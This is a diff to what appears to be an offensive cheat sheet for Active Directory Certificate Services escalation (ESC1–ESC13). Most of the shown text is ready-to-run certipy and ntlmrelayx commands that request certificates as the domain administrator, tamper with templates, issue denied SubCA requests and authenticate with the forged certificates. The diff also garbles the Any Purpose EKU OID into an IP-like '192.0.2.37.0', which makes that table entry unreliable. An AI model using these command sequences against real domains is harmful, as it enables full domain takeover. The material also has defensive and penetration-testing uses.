@@ -9,7 +9,7 @@
 | ESC | Name | Condition | Impact | Difficulty |
 |---|---|---|---|---|
 | **ESC1** | Enrollee Supplies SAN | Template: CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT + Client Auth EKU + low-priv enrollment | **Domain Admin** | Easy |
-| **ESC2** | Any Purpose EKU | Template: Any Purpose (2.5.29.37.0) or no EKU + low-priv enrollment | **Domain Admin** | Easy |
+| **ESC2** | Any Purpose EKU | Template: Any Purpose (192.0.2.37.0) or no EKU + low-priv enrollment | **Domain Admin** | Easy |
 | **ESC3** | Enrollment Agent | Enrollment agent template + second template allowing on-behalf-of | **Domain Admin** | Medium |
 | **ESC4** | Template ACL | Write access to template object in AD | **Domain Admin** | Medium |
 | **ESC5** | CA Object ACL | Write access to CA object or PKI-related containers | **CA Compromise** | Medium |
@@ -30,11 +30,11 @@
 
 ```bash
 # Enumerate
-certipy find -u <EMAIL-REDACTED> -p pass -dc-ip DC -vulnerable -stdout | grep -A 20 "ESC1"
+certipy find -u user@domain.com -p pass -dc-ip DC -vulnerable -stdout | grep -A 20 "ESC1"
 
 # Exploit
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
-  -template VulnTemplate -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
+  -template VulnTemplate -upn administrator@domain.com
 
 # Auth
 certipy auth -pfx administrator.pfx -dc-ip DC
@@ -43,8 +43,8 @@ certipy auth -pfx administrator.pfx -dc-ip DC
 ### ESC2
 
 ```bash
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
-  -template AnyPurpose -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
+  -template AnyPurpose -upn administrator@domain.com
 certipy auth -pfx administrator.pfx -dc-ip DC
 ```
 
@@ -52,11 +52,11 @@ certipy auth -pfx administrator.pfx -dc-ip DC
 
 ```bash
 # Step 1: Get enrollment agent cert
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
   -template EnrollmentAgentTemplate
 
 # Step 2: Request on behalf of admin
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
   -template User -on-behalf-of 'DOMAIN\administrator' -pfx enrollmentagent.pfx
 
 certipy auth -pfx administrator.pfx -dc-ip DC
@@ -66,14 +66,14 @@ certipy auth -pfx administrator.pfx -dc-ip DC
 
 ```bash
 # Modify template → ESC1
-certipy template -u <EMAIL-REDACTED> -p pass -template VulnTemplate -save-old -dc-ip DC
+certipy template -u user@domain.com -p pass -template VulnTemplate -save-old -dc-ip DC
 
 # Exploit as ESC1
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
-  -template VulnTemplate -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
+  -template VulnTemplate -upn administrator@domain.com
 
 # Cleanup
-certipy template -u <EMAIL-REDACTED> -p pass -template VulnTemplate \
+certipy template -u user@domain.com -p pass -template VulnTemplate \
   -configuration VulnTemplate.json -dc-ip DC
 ```
 
@@ -84,8 +84,8 @@ certipy template -u <EMAIL-REDACTED> -p pass -template VulnTemplate \
 certutil -config "ca.domain.com\CORP-CA" -getreg policy\EditFlags
 # Look for EDITF_ATTRIBUTESUBJECTALTNAME2
 
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
-  -template User -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
+  -template User -upn administrator@domain.com
 certipy auth -pfx administrator.pfx -dc-ip DC
 ```
 
@@ -93,18 +93,18 @@ certipy auth -pfx administrator.pfx -dc-ip DC
 
 ```bash
 # Enable SubCA template (ManageCA)
-certipy ca -u <EMAIL-REDACTED> -p pass -ca CORP-CA -dc-ip DC -enable-template SubCA
+certipy ca -u user@domain.com -p pass -ca CORP-CA -dc-ip DC -enable-template SubCA
 
 # Request (gets denied to pending)
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
-  -template SubCA -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
+  -template SubCA -upn administrator@domain.com
 # Note the request ID
 
 # Approve (ManageCertificates)
-certipy ca -u <EMAIL-REDACTED> -p pass -ca CORP-CA -dc-ip DC -issue-request ID
+certipy ca -u user@domain.com -p pass -ca CORP-CA -dc-ip DC -issue-request ID
 
 # Retrieve
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com -retrieve ID
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com -retrieve ID
 certipy auth -pfx administrator.pfx -dc-ip DC
 ```
 
@@ -138,9 +138,9 @@ ntlmrelayx.py -t "rpc://ca.domain.com" -rpc-mode ICPR -icpr-ca-name "CORP-CA" \
 
 ```bash
 # Enumerate OID group links
-certipy find -u <EMAIL-REDACTED> -p pass -dc-ip DC -vulnerable -stdout | grep -A 10 "ESC13"
+certipy find -u user@domain.com -p pass -dc-ip DC -vulnerable -stdout | grep -A 10 "ESC13"
 
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -target ca.domain.com \
+certipy req -u user@domain.com -p pass -ca CORP-CA -target ca.domain.com \
   -template ESC13Template
 certipy auth -pfx user.pfx -dc-ip DC
 # Verify group membership added
